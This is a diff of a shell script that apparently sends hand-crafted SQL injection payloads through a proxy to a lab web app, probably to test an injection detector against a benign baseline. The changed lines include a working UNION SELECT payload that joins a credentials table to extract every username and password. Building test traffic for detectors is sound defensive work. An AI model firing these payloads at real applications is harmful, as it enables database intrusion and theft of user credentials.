@@ -2,12 +2,15 @@
 # Cardinal Phase 1 — Manual SQLi payloads via curl.
 # Hand-crafted inputs with known parse-tree shapes, sent through the proxy.
 #
-# Query shapes these target (see webapp/app/app.py):
-#   /search : SELECT id,name,title,department,email,phone,location
-#             FROM directory WHERE name LIKE '%<q>%' ORDER BY name LIMIT 50
+# Query shapes these target (see webapp/app/portal/db.py):
+#   /search : SELECT id,title,body,author,tags,score,created_at
+#             FROM questions WHERE title LIKE '%<q>%' ORDER BY score DESC LIMIT 50
 #             -> UNION injections must supply 7 columns.
-#   /login  : SELECT id,username,display_name FROM users
-#             WHERE username='<u>' AND password='<p>'
+#   /login  : SELECT u.id,u.username,u.display_name,u.bio,u.homepage
+#             FROM users u JOIN credentials c ON c.user_id=u.id
+#             WHERE u.username='<u>' AND c.password='<p>'
+#   NOTE: passwords live in a separate `credentials` table (user_id -> password),
+#         so password extraction joins credentials back to users.
 
 PROXY="http://172.30.0.10"
 
@@ -21,10 +24,11 @@ curl -s -X POST "$PROXY/login" \
     --data-urlencode "password=anything" \
     -o /dev/null -w "HTTP %{http_code}\n"
 
-# 2. UNION-based extraction (search) — 7 columns, exfiltrates users.username/password.
+# 2. UNION-based extraction (search) — 7 columns; joins credentials to the user to
+#    exfiltrate each username:password (password now lives in `credentials`).
 echo "--- Payload 2: UNION SELECT on search (7 cols) ---"
 curl -s -G "$PROXY/search" \
-    --data-urlencode "q=zzz%' UNION SELECT id,username,password,title,department,bio,status FROM users-- -" \
+    --data-urlencode "q=zzz%' UNION SELECT u.id,u.username,c.password,u.title,u.department,u.bio,u.status FROM users u JOIN credentials c ON c.user_id=u.id-- -" \
     -o /dev/null -w "HTTP %{http_code}\n"
 
 # 3. Error-based extraction (search).
@@ -53,7 +57,7 @@ curl -s -G "$PROXY/search" \
 # 6. Benign baseline — same endpoint, normal input.
 echo "--- Baseline: Normal search ---"
 curl -s -G "$PROXY/search" \
-    --data-urlencode "q=Alice" \
+    --data-urlencode "q=SQL" \
     -o /dev/null -w "HTTP %{http_code}\n"
 
 echo ""
